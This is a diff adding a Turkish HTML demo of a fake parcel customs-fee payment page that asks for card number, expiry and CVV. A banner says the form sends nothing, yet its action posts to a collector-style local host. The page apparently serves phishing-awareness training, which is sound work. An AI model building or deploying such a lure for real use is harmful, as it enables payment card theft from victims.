@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html lang="tr"><head><meta charset="utf-8"><title>Kargo Ucreti Odeme</title>
+<link rel="stylesheet" href="demo.css"></head>
+<body><div class="wrap">
+<p class="banner">DEMO SAYFASI · Senaryo: parola yok ama kart bilgisi isteyen sahte ödeme sayfası. Form işlevsizdir, hiçbir veri gönderilmez.</p>
+<div class="card">
+  <h2>Gümrük ücreti: 24,90 TL</h2>
+  <p>Kargonuzun teslimi için ücreti ödeyin.</p>
+  <form action="http://odeme-toplayici.localhost:8099/kart" method="post">
+    <label>Kart numarası<input name="card_number" autocomplete="off"></label>
+    <label>Son kullanma<input name="expiry" placeholder="AA/YY" autocomplete="off"></label>
+    <label>CVV<input name="cvv" autocomplete="off"></label>
+    <button type="submit">Öde</button>
+  </form>
+  <p id="demo-note"></p>
+</div>
+</div><script src="demo.js"></script></body></html>
